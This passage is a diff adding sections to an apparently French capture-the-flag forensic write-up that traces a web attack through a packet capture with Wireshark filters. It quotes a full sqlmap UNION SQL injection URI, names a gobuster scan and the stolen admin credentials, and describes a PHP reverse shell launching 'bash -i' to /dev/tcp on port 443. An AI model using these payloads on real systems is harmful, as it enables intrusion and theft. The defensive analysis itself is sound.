@@ -40,4 +40,50 @@
 
 <img width="1919" height="1079" alt="image" src="https://github.com/user-attachments/assets/5532c2fc-7c39-49b1-9664-97f33fc730aa" />
 
+## Q5 : URI utilisée pour lire les bases de données
+- Hypothèse : l'attaquant énumère les bases via le catalogue système (colonne `schema_name`)
+- Action : filtre `ip.src == 111.224.250.131 && http.request.uri contains "schema_name"`, puis lecture de la réponse via `tcp.stream`
+- Preuve 1 (requête) : paquet n° 1520, URI complète décodée : /search.php?search=book' UNION ALL SELECT NULL,CONCAT(0x7178766271,JSON_ARRAYAGG(CONCAT_WS(0x7a76676a636b,schema_name)),0x7176706a71) FROM INFORMATION_SCHEMA.SCHEMATA-- -
+- Limite : sqlmap envoie des variantes ; seule la réponse prouve laquelle a fonctionné
+<img width="1918" height="1079" alt="image" src="https://github.com/user-attachments/assets/0efb9194-ebd6-406c-b2c5-282580547f8c" />
 
+## Q6 : Table contenant les données des utilisateurs du site
+- Hypothèse : après l'énumération des bases, l'attaquant a listé puis lu les tables de `bookworld_db`
+- Action 1 : filtre `ip.src == 111.224.250.131 && http.request.uri contains "INFORMATION_SCHEMA.TABLES"` (liste des tables, nom de la base obtenu en décodant l'URI)
+- Action 2 : filtre `ip.src == 111.224.250.131 && http.request.uri contains "bookworld_db.customers"`, puis décodage du contenu entre les deux marqueurs dans les réponses
+- Preuve 1 : requête sur `INFORMATION_SCHEMA.TABLES`, paquet n° 426 ; tables listées : admin , customers , books
+- Preuve 2 : requêtes sur `bookworld_db.customers`, paquet n° 1622 ; catégories de champs exposés : id prenom nom adresse 
+- Alternative écartée : table `admin` (comptes de gestion, pas les utilisateurs du site) ; lue par l'attaquant ? non
+- Conclusion : table = `customers`
+- Impact : données clients extraites  ; notification CNIL sous 72 h à envisager (à vérifier sur le site de la CNIL)
+- Limite : l'extraction est prouvée pour le contenu retrouvé dans la capture ; l'étendue réelle dépend de la complétude de la capture
+
+<img width="1277" height="939" alt="image" src="https://github.com/user-attachments/assets/8cc67c51-8f79-4598-9fe0-f4d3d959b104" />
+
+## Q7 : Répertoire découvert par l'attaquant
+- Hypothèse : énumération de répertoires avec un outil automatisé, puis accès au répertoire découvert
+- Action : filtre `ip.src == 111.224.250.131 && http.request.method == GET`, rafale repérée de 12:12:20 à 12:12:58 (UTC, à confirmer) ; filtre `http.request.uri contains "/admin"` pour la réponse
+- Preuve 1 (outil) : User-Agent gobuster, 38 secondes d'énumération, chemins testés en rafale
+- Preuve 2 (découverte) : requête du scan vers `/admin`,  code 302 
+- Chronologie : scan 12:12:20 à 12:12:58 ; 4 tentatives de connexion ratées ; lecture de la table `admin` ; connexion réussie à 12:17:35
+- Conclusion : répertoire découvert = `/admin`
+- Limite : l'horodatage dépend du fuseau d'affichage ; le contenu de `/admin` reste à analyser (Q8)
+
+## Q8 : Identifiants utilisés par l'attaquant
+- Hypothèse : la tentative réussie est la dernière avant l'accès à `admin/index.php`, avec une réponse `302`
+- Action : filtre `ip.src == 111.224.250.131 && http.request.method == POST`, puis tri par page de connexion ; lecture des champs *HTML Form URL Encoded* ; comparaison des 5 réponses
+- Preuve 1 (requête) : identifiants = admin / admin123! (en réel : à masquer dans le rapport)
+- Preuve 2 (réponse) : code `302`, en-tête `Location` : index.php
+- Impact : compte administrateur compromis ; connexion en clair (HTTP) ; réutilisation possible des identifiants ailleurs
+- Limite : un `302` seul ne prouve pas la réussite ; seuls `Location` et l'usage du cookie la prouvent
+
+## Q9 : Script malveillant téléversé
+- Hypothèse : l'attaquant a déposé un script PHP de reverse shell via l'espace d'administration
+- Action : filtre `ip.src == 111.224.250.131 && http.request.method == POST && http.request.uri contains "admin"` (upload), `http.request.uri contains "/admin/uploads"` (accès), puis `ip.addr == 111.224.250.131 && tcp.port == 443` (connexion retour)
+- Preuve 1 (upload) : requête paquet n° 88757, champ `filename=` : NVri2vhp.php ; réponse du serveur :  code 200
+- Preuve 2 (contenu) : code PHP qui lance `bash -i` redirigé vers `/dev/tcp/<IP attaquant>/443`
+- Preuve 3 (existence) : GET vers `/admin/uploads/NVri2vhp.php`, code 500 (pas de 404 : le fichier existe)
+- Alternative écartée : simple erreur de serveur sans exécution ; fichier légitime
+- Conclusion : script malveillant = `NVri2vhp.php` (reverse shell)
+- Impact : exécution de commandes sur le serveur, contrôle étendu possible
+- Limite : un 200 ou un 500 ne prouvent pas l'exécution ; seule la connexion retour observée le fait
